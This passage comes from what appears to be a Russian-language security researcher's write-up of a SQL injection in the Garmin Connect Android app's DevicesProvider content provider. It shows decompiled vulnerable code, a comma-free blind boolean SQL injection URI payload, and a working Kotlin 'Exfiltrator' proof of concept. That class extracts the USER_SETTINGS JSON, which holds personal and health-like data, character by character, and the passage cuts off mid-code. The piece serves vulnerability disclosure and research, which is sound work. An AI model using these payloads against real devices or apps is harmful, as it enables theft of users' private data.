+</span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="p">}</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="nd">@Override</span><span class="w"> </span><span class="c1">// android.content.ContentProvider</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="kd">public</span><span class="w"> </span><span class="kd">final</span><span class="w"> </span><span class="n">Cursor</span><span class="w"> </span><span class="nf">query</span><span class="p">(</span><span class="n">Uri</span><span class="w"> </span><span class="n">uri</span><span class="p">,</span><span class="w"> </span><span class="n">String</span><span class="o">[]</span><span class="w"> </span><span class="n">strArr</span><span class="p">,</span><span class="w"> </span><span class="n">String</span><span class="w"> </span><span class="n">str</span><span class="p">,</span><span class="w"> </span><span class="n">String</span><span class="o">[]</span><span class="w"> </span><span class="n">strArr2</span><span class="p">,</span><span class="w"> </span><span class="n">String</span><span class="w"> </span><span class="n">str2</span><span class="p">)</span><span class="w"> </span><span class="kd">throws</span><span class="w"> </span><span class="n">Throwable</span><span class="w"> </span><span class="p">{</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">		</span><span class="kt">int</span><span class="w"> </span><span class="n">iMatch</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">f23097a</span><span class="p">.</span><span class="na">match</span><span class="p">(</span><span class="n">uri</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">		</span><span class="p">...</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">iMatch</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="n">1</span><span class="p">)</span><span class="w"> </span><span class="p">{</span><span class="w">  </span><span class="c1">// /devices/product_nbrs/*</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="n">z7</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="kc">true</span><span class="p">;</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="p">}</span><span class="w"> </span><span class="k">else</span><span class="w"> </span><span class="p">{</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">iMatch</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="n">2</span><span class="p">)</span><span class="w"> </span><span class="p">{</span><span class="w">  </span><span class="c1">// /devices</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">                </span><span class="k">return</span><span class="w"> </span><span class="n">m10126a</span><span class="p">(</span><span class="n">C2471p</span><span class="p">.</span><span class="na">m5655z</span><span class="p">(),</span><span class="w"> </span><span class="kc">true</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="p">}</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">iMatch</span><span class="w"> </span><span class="o">!=</span><span class="w"> </span><span class="n">3</span><span class="p">)</span><span class="w"> </span><span class="p">{</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">                </span><span class="k">return</span><span class="w"> </span><span class="kc">null</span><span class="p">;</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="p">}</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="n">z7</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="kc">false</span><span class="p">;</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="p">}</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">		</span><span class="p">...</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="n">String</span><span class="o">[]</span><span class="w"> </span><span class="n">strArrSplit</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">uri</span><span class="p">.</span><span class="na">getLastPathSegment</span><span class="p">().</span><span class="na">split</span><span class="p">(</span><span class="s">&#34;,&#34;</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="n">StringBuilder</span><span class="w"> </span><span class="n">sb2</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="k">new</span><span class="w"> </span><span class="n">StringBuilder</span><span class="p">(</span><span class="s">&#34;product_nbr&#34;</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">strArrSplit</span><span class="p">.</span><span class="na">length</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="n">1</span><span class="p">)</span><span class="w"> </span><span class="p">{</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="n">sb2</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="s">&#34;=&#39;&#34;</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="n">sb2</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="n">strArrSplit</span><span class="o">[</span><span class="n">0</span><span class="o">]</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="n">sb2</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="s">&#34;&#39;&#34;</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="p">}</span><span class="w"> </span><span class="k">else</span><span class="w"> </span><span class="p">{</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="n">sb2</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="s">&#34; IN(&#34;</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="k">while</span><span class="w"> </span><span class="p">(</span><span class="n">i12</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="n">strArrSplit</span><span class="p">.</span><span class="na">length</span><span class="p">)</span><span class="w"> </span><span class="p">{</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">                </span><span class="n">sb2</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="s">&#34;&#39;&#34;</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">                </span><span class="n">sb2</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="n">strArrSplit</span><span class="o">[</span><span class="n">i12</span><span class="o">]</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">                </span><span class="n">sb2</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="s">&#34;&#39;&#34;</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">                </span><span class="n">i12</span><span class="o">++</span><span class="p">;</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">                </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">i12</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="n">strArrSplit</span><span class="p">.</span><span class="na">length</span><span class="p">)</span><span class="w"> </span><span class="p">{</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">                    </span><span class="n">sb2</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="s">&#34;,&#34;</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">                </span><span class="p">}</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="p">}</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="n">sb2</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="s">&#34;)&#34;</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="p">}</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="p">...</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">	    </span><span class="n">cursorQuery</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">AbstractC19805f</span><span class="p">.</span><span class="na">m30561s</span><span class="p">().</span><span class="na">query</span><span class="p">(</span><span class="s">&#34;devices&#34;</span><span class="p">,</span><span class="w"> </span><span class="kc">null</span><span class="p">,</span><span class="w"> </span><span class="n">sb2</span><span class="p">.</span><span class="na">toString</span><span class="p">(),</span><span class="w"> </span><span class="kc">null</span><span class="p">,</span><span class="w"> </span><span class="kc">null</span><span class="p">,</span><span class="w"> </span><span class="kc">null</span><span class="p">,</span><span class="w"> </span><span class="s">&#34;is_connected desc, last_connected_timestamp desc&#34;</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="k">return</span><span class="w"> </span><span class="n">m10126a</span><span class="p">(</span><span class="n">C1046i9</span><span class="p">.</span><span class="na">m2940s</span><span class="p">(</span><span class="n">arrayList3</span><span class="p">),</span><span class="w"> </span><span class="n">z7</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="p">}</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="p">...</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="p">}</span><span class="w">
+</span></span></span></code></pre></div><p>Я немного урезал и упростил декомпилированный код провайдера чтобы читателю была лучше понятна суть происходящего. По сути провайдер проверяет переданный URI на соответствие заданному шаблону и в случае успеха вызывает метод <code>query</code>,  который в свою очередь пытается определить запросил ли пользователь все данные сразу или указал конкретный идентификатор. Также тут есть есть интересная возможность передать не один идентификатор, а несколько через запятую. Это в итоге изменит финальный SQL запрос к базе данных. И если внимательно присмотреться к алгоритму сборки запроса, то сразу становится понятно, что здесь может быть SQL-инъекция, потому что запрос собирается с помощью <code>StringBuilder</code> без какой-либо санитизации.</p>
+<p>Вообще, SQL-инъекции в провайдерах - не редкость. Их <a href="https://blog.ostorlab.co/android-sql-contentProvider-sql-injections.html">находят</a> даже в системных провайдерах, но Google даже не думает их исправлять. Почему так? Ответ прост — в большинстве случаев за провайдером стоит база данных состоящая из одной таблицы (плюс служебные), или же остальные таблицы являются вспомогательными к основной и не представляют интереса. Поэтому фактически, если удалось получить данные из провайдера и эти данные полезные, то этого достаточно для подтверждения уязвимости.</p>
+<p>Но здесь мне повезло и инъекция была вполне себе полезной, потому что база данных, к которой обращался провайдер, содержала несколько полезных таблиц:
+
+  
+
+<div class="box fancy-figure caption-position-bottom" >
+  <figure itemprop="associatedMedia" itemscope itemtype="http://schema.org/ImageObject">
+    <div class="img">
+      <img itemprop="thumbnail" src="/img/injection-for-an-athlete/database.png" alt="/img/injection-for-an-athlete/database.png"/>
+    </div>
+    <a href="/img/injection-for-an-athlete/database.png" itemprop="contentUrl" target="_blank"></a>
+  </figure>
+</div>
+
+
+Например таблица <code>json</code>, содержит довольно подробную информацию о параметрах пользователя. В том числе данные, которые можно отнести к медицинским. На этом этапе вся необходимая информация для атаки собрана и можно приступать к разработке эксплойта.</p>
+<h2 id="эксплуатация-уязвимости">Эксплуатация уязвимости</h2>
+<p>Для обращения по URI подверженного инъекции необходимо сначала узнать идентификатор устройства. Это довольно легко сделать выполнив базовый запрос на получение списка устройств. Для простоты повествования все промежуточные запросы я буду демонстрировать с помощью <code>adb</code>.
+
+  
+
+<div class="box fancy-figure caption-position-bottom" >
+  <figure itemprop="associatedMedia" itemscope itemtype="http://schema.org/ImageObject">
+    <div class="img">
+      <img itemprop="thumbnail" src="/img/injection-for-an-athlete/query.png" alt="/img/injection-for-an-athlete/query.png"/>
+    </div>
+    <a href="/img/injection-for-an-athlete/query.png" itemprop="contentUrl" target="_blank"></a>
+  </figure>
+</div>
+
+</p>
+<p>С помощью этого запроса извлекается первый элемент знаний - номер продукта. Конечно у пользователя может быть подключено несколько устройств, но это никак не влияет на саму цепочку эксплуатации. Все показанные далее шаги применимы к любым подключенным устройствам. Теперь, используя полученный номер устройства можно сделать запрос к URI <code>content://com.garmin.android.apps.connectmobile.contentprovider.devices/devices/product_nbrs/2158</code>, который должен вернуть ту же информацию, что и на скриншоте выше. При этом важно понимать, что к базе данных будет сделан следующий запрос:</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sql" data-lang="sql"><span class="line"><span class="cl"><span class="k">SELECT</span><span class="w"> </span><span class="o">*</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">devices</span><span class="w"> </span><span class="k">WHERE</span><span class="w"> </span><span class="n">product_nbr</span><span class="o">=</span><span class="s1">&#39;2158&#39;</span><span class="w"> </span><span class="k">ORDER</span><span class="w"> </span><span class="k">BY</span><span class="w"> </span><span class="n">is_connected</span><span class="w"> </span><span class="k">desc</span><span class="p">,</span><span class="w"> </span><span class="n">last_connected_timestamp</span><span class="w"> </span><span class="k">desc</span><span class="w">
+</span></span></span></code></pre></div><p>Из него хорошо видна точка инъекции. И на этом история могла бы и закончиться обычной Union-based инъекцией если бы не способ, которым этот провайдер работает с данными из курсора БД. Насколько я успел понять, там используется обертка, которая берет из ответа только определенные поля с определенными типами и возвращает этот набор в качестве результата. Зачем при этом запрашивать все поля через <code>*</code> в запросе - для меня загадка. Впрочем задачу реализации Union-based инъекции я оставлю для эстетов, а получение данных буду показывать с помощью Boolean-based blind инъекции.</p>
+<p>Но это не все проблемы, с которыми я столкнулся при эксплуатации данной уязвимости. Было одно важное условие: полностью избегать запятых в запросах. Это ограничение продиктовано следующим кодом из провайдера:</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-java" data-lang="java"><span class="line"><span class="cl"><span class="n">String</span><span class="o">[]</span><span class="w"> </span><span class="n">strArrSplit</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">uri</span><span class="p">.</span><span class="na">getLastPathSegment</span><span class="p">().</span><span class="na">split</span><span class="p">(</span><span class="s">&#34;,&#34;</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="n">StringBuilder</span><span class="w"> </span><span class="n">sb2</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="k">new</span><span class="w"> </span><span class="n">StringBuilder</span><span class="p">(</span><span class="s">&#34;product_nbr&#34;</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">strArrSplit</span><span class="p">.</span><span class="na">length</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="n">1</span><span class="p">)</span><span class="w"> </span><span class="p">{</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="n">sb2</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="s">&#34;=&#39;&#34;</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="n">sb2</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="n">strArrSplit</span><span class="o">[</span><span class="n">0</span><span class="o">]</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="n">sb2</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="s">&#34;&#39;&#34;</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="p">}</span><span class="w"> </span><span class="k">else</span><span class="w"> </span><span class="p">{</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="n">sb2</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="s">&#34; IN(&#34;</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="k">while</span><span class="w"> </span><span class="p">(</span><span class="n">i12</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="n">strArrSplit</span><span class="p">.</span><span class="na">length</span><span class="p">)</span><span class="w"> </span><span class="p">{</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="n">sb2</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="s">&#34;&#39;&#34;</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="n">sb2</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="n">strArrSplit</span><span class="o">[</span><span class="n">i12</span><span class="o">]</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="n">sb2</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="s">&#34;&#39;&#34;</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="n">i12</span><span class="o">++</span><span class="p">;</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">i12</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="n">strArrSplit</span><span class="p">.</span><span class="na">length</span><span class="p">)</span><span class="w"> </span><span class="p">{</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="n">sb2</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="s">&#34;,&#34;</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="p">}</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="p">}</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="n">sb2</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="s">&#34;)&#34;</span><span class="p">);</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="p">}</span><span class="w">
+</span></span></span></code></pre></div><p>Он позволяет делать запросы к провайдеру используя такие URI конструкции: <code>content://com.garmin.android.apps.connectmobile.contentprovider.devices/devices/product_nbrs/2158,2159</code>. Далее это преобразуется в запрос с использованием оператора <code>IN</code>:</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sql" data-lang="sql"><span class="line"><span class="cl"><span class="k">SELECT</span><span class="w"> </span><span class="o">*</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">devices</span><span class="w"> </span><span class="k">WHERE</span><span class="w"> </span><span class="n">product_nbr</span><span class="w"> </span><span class="k">IN</span><span class="p">(</span><span class="s1">&#39;2158&#39;</span><span class="p">,</span><span class="s1">&#39;2159&#39;</span><span class="p">)</span><span class="w"> </span><span class="k">ORDER</span><span class="w"> </span><span class="k">BY</span><span class="w"> </span><span class="n">is_connected</span><span class="w"> </span><span class="k">desc</span><span class="p">,</span><span class="w"> </span><span class="n">last_connected_timestamp</span><span class="w"> </span><span class="k">desc</span><span class="w">
+</span></span></span></code></pre></div><p>Нужно ли говорить, что это все вносит ненужный хаос в происходящее и приводит к escaping hell в полезной нагрузке. Также это ограничение повлияло на дальнейший выбор подходов к извлечению данных сильно сузив количество возможных техник. В итоге, финальная базовая полезная нагрузка для обращения к провайдеру выглядит так:</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">content</span><span class="p">:</span><span class="o">//</span><span class="n">com</span><span class="o">.</span><span class="n">garmin</span><span class="o">.</span><span class="n">android</span><span class="o">.</span><span class="n">apps</span><span class="o">.</span><span class="n">connectmobile</span><span class="o">.</span><span class="n">contentprovider</span><span class="o">.</span><span class="n">devices</span><span class="o">/</span><span class="n">devices</span><span class="o">/</span><span class="n">product_nbrs</span><span class="o">/</span><span class="mi">2158</span><span class="s1">&#39; AND (SELECT cached_val LIKE $payload || char(37) ESCAPE &#39;</span>\\<span class="s1">&#39; FROM json WHERE concept_name=&#39;</span><span class="n">USER_SETTINGS</span><span class="s1">&#39;)--</span>
+</span></span></code></pre></div><p>Суть полезной нагрузки сводится к посимвольному извлечению данных из записи с ключом <code>USER_SETTINGS</code> таблицы <code>json</code>. При обращении к провайдеру таким образом, будет выполнен запрос примерно такого содержания:</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-SQL" data-lang="SQL"><span class="line"><span class="cl"><span class="k">SELECT</span><span class="w"> </span><span class="o">*</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">devices</span><span class="w"> </span><span class="k">WHERE</span><span class="w"> </span><span class="n">product_nbr</span><span class="o">=</span><span class="s1">&#39;2158&#39;</span><span class="w"> </span><span class="k">AND</span><span class="w"> </span><span class="p">(</span><span class="k">SELECT</span><span class="w"> </span><span class="n">cached_val</span><span class="w"> </span><span class="k">LIKE</span><span class="w"> </span><span class="s1">&#39;_&#39;</span><span class="w"> </span><span class="o">||</span><span class="w"> </span><span class="nb">char</span><span class="p">(</span><span class="mi">58</span><span class="p">)</span><span class="w"> </span><span class="o">||</span><span class="w"> </span><span class="nb">char</span><span class="p">(</span><span class="mi">37</span><span class="p">)</span><span class="w"> </span><span class="k">ESCAPE</span><span class="w"> </span><span class="s1">&#39;\&#39;</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">json</span><span class="w"> </span><span class="k">WHERE</span><span class="w"> </span><span class="n">concept_name</span><span class="o">=</span><span class="s1">&#39;USER_SETTINGS&#39;</span><span class="p">)</span><span class="w">
+</span></span></span></code></pre></div><p>Который благодаря символу подстановки в операторе <code>LIKE</code> и конкатенации с проверяемым символом будет постепенно извлекать данные из целевого поля <code>cached_val</code>. Поскольку содержимое этого поля представляет собой json, то потребовалось дополнительное экранирование симого символа <code>_</code>, который является валидным разделителем в данных. В итоге, собрав все вместе получаем такой класс для осуществления Blind SQL Injection атаки на провайдер <code>com.garmin.android.apps.connectmobile.contentprovider.DevicesProvider</code>:</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-kotlin" data-lang="kotlin"><span class="line"><span class="cl"><span class="k">package</span> <span class="nn">com.ptsecurity.garminsqlipoc</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="k">import</span> <span class="nn">android.annotation.SuppressLint</span>
+</span></span><span class="line"><span class="cl"><span class="k">import</span> <span class="nn">android.content.Context</span>
+</span></span><span class="line"><span class="cl"><span class="k">import</span> <span class="nn">android.database.Cursor</span>
+</span></span><span class="line"><span class="cl"><span class="k">import</span> <span class="nn">android.net.Uri</span>
+</span></span><span class="line"><span class="cl"><span class="k">import</span> <span class="nn">android.util.Log</span>
+</span></span><span class="line"><span class="cl"><span class="k">import</span> <span class="nn">kotlinx.coroutines.Dispatchers</span>
+</span></span><span class="line"><span class="cl"><span class="k">import</span> <span class="nn">kotlinx.coroutines.flow.Flow</span>
+</span></span><span class="line"><span class="cl"><span class="k">import</span> <span class="nn">kotlinx.coroutines.flow.flow</span>
+</span></span><span class="line"><span class="cl"><span class="k">import</span> <span class="nn">kotlinx.coroutines.withContext</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="k">class</span> <span class="nc">Exfiltrator</span><span class="p">(</span><span class="k">private</span> <span class="k">val</span> <span class="py">context</span><span class="p">:</span> <span class="n">Context</span><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">    <span class="nd">@SuppressLint</span><span class="p">(</span><span class="s2">&#34;Range&#34;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">    <span class="k">fun</span> <span class="nf">startAttack</span><span class="p">():</span> <span class="n">Flow</span><span class="p">&lt;</span><span class="n">String</span><span class="p">&gt;</span> <span class="p">=</span> <span class="n">flow</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">        <span class="k">val</span> <span class="py">data</span> <span class="p">=</span> <span class="n">mutableListOf</span><span class="p">&lt;</span><span class="n">String</span><span class="p">&gt;()</span>
+</span></span><span class="line"><span class="cl">        <span class="k">var</span> <span class="py">sequenceIdx</span> <span class="p">=</span> <span class="mi">0</span>
+</span></span><span class="line"><span class="cl">        <span class="k">var</span> <span class="py">productNbr</span> <span class="p">=</span> <span class="s2">&#34;&#34;</span>
+</span></span><span class="line"><span class="cl">        <span class="k">var</span> <span class="py">payload</span><span class="p">:</span> <span class="n">String</span>
+</span></span><span class="line"><span class="cl">        <span class="k">var</span> <span class="py">uri</span><span class="p">:</span> <span class="n">Uri</span>
+</span></span><span class="line"><span class="cl">        <span class="k">var</span> <span class="py">nextChar</span><span class="p">:</span> <span class="n">Char</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">        <span class="c1">// Query to extract existing product number
+</span></span></span><span class="line"><span class="cl">        <span class="n">context</span><span class="p">.</span><span class="n">contentResolver</span><span class="p">.</span><span class="n">query</span><span class="p">(</span>
+</span></span><span class="line"><span class="cl">            <span class="nc">Uri</span><span class="p">.</span><span class="n">parse</span><span class="p">(</span><span class="s2">&#34;content://com.garmin.android.apps.connectmobile.contentprovider.devices/devices&#34;</span><span class="p">),</span>
+</span></span><span class="line"><span class="cl">            <span class="k">null</span><span class="p">,</span>
+</span></span><span class="line"><span class="cl">            <span class="k">null</span><span class="p">,</span>
+</span></span><span class="line"><span class="cl">            <span class="k">null</span><span class="p">,</span>
+</span></span><span class="line"><span class="cl">            <span class="k">null</span>
+</span></span><span class="line"><span class="cl">        <span class="p">)</span><span class="o">?.</span><span class="n">let</span> <span class="p">{</span> <span class="n">cursor</span> <span class="o">-&gt;</span>
+</span></span><span class="line"><span class="cl">            <span class="k">if</span> <span class="p">(</span><span class="n">cursor</span><span class="p">.</span><span class="n">count</span> <span class="o">==</span> <span class="mi">0</span><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">                <span class="k">return</span><span class="nd">@flow</span>
+</span></span><span class="line"><span class="cl">            <span class="p">}</span>
+</span></span><span class="line"><span class="cl">            <span class="n">cursor</span><span class="p">.</span><span class="n">moveToFirst</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">            <span class="n">productNbr</span> <span class="p">=</span> <span class="n">cursor</span><span class="p">.</span><span class="n">getString</span><span class="p">(</span><span class="n">cursor</span><span class="p">.</span><span class="n">getColumnIndex</span><span class="p">(</span><span class="s2">&#34;product_nbr&#34;</span><span class="p">))</span>
+</span></span><span class="line"><span class="cl">        <span class="p">}</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">        <span class="c1">// Series of queries to exfiltrate all user settings
+</span></span></span><span class="line"><span class="cl">        <span class="k">for</span> <span class="p">(</span><span class="n">i</span> <span class="k">in</span> <span class="mi">0</span><span class="o">..</span><span class="mi">1544</span><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">            <span class="k">if</span> <span class="p">(</span><span class="n">i</span> <span class="p">%</span> <span class="mi">200</span> <span class="o">==</span> <span class="mi">0</span><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">                <span class="nc">Log</span><span class="p">.</span><span class="n">d</span><span class="p">(</span><span class="n">TAG</span><span class="p">,</span> <span class="s2">&#34;Partially extracted data: </span><span class="si">${data.joinToString(separator = &#34;&#34;)}</span><span class="s2">&#34;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">                <span class="n">emit</span><span class="p">(</span><span class="k">data</span><span class="p">.</span><span class="n">joinToString</span><span class="p">(</span><span class="n">separator</span> <span class="p">=</span> <span class="s2">&#34;&#34;</span><span class="p">))</span>
+</span></span><span class="line"><span class="cl">            <span class="p">}</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">            <span class="k">while</span> <span class="p">(</span><span class="n">sequenceIdx</span> <span class="p">&lt;</span> <span class="nc">OPTIMIZED_SEQUENCE</span><span class="p">.</span><span class="n">length</span><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">                <span class="n">nextChar</span> <span class="p">=</span> <span class="n">OPTIMIZED_SEQUENCE</span><span class="p">[</span><span class="n">sequenceIdx</span><span class="p">]</span>
+</span></span><span class="line"><span class="cl">                <span class="n">payload</span> <span class="p">=</span> <span class="s2">&#34;&#39;</span><span class="si">${&#34;_&#34;.repeat(i)}</span><span class="s2">&#39;||</span><span class="si">${if (nextChar == &#39;_&#39;) &#34;&#39;\\&#39;||&#34; else &#34;&#34;}</span><span class="s2">char(</span><span class="si">${nextChar.code}</span><span class="s2">)&#34;</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">                <span class="n">uri</span> <span class="p">=</span>
+</span></span><span class="line"><span class="cl">                    <span class="nc">Uri</span><span class="p">.</span><span class="n">parse</span><span class="p">(</span><span class="s2">&#34;content://com.garmin.android.apps.connectmobile.contentprovider.devices/devices/product_nbrs/</span><span class="si">$productNbr</span><span class="s2">&#39; AND (SELECT cached_val LIKE </span><span class="si">$payload</span><span class="s2"> || char(37) ESCAPE &#39;</span><span class="se">\\</span><span class="s2">&#39; FROM json WHERE concept_name=&#39;USER_SETTINGS&#39;)--&#34;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">                <span class="k">if</span> <span class="p">(</span><span class="n">query</span><span class="p">(</span><span class="n">uri</span><span class="p">))</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">                    <span class="k">data</span><span class="p">.</span><span class="n">add</span><span class="p">(</span><span class="n">nextChar</span><span class="p">.</span><span class="n">toString</span><span class="p">())</span>
+</span></span><span class="line"><span class="cl">                    <span class="n">sequenceIdx</span> <span class="p">=</span> <span class="mi">0</span>
+</span></span><span class="line"><span class="cl">                    <span class="k">break</span>
+</span></span><span class="line"><span class="cl">                <span class="p">}</span>
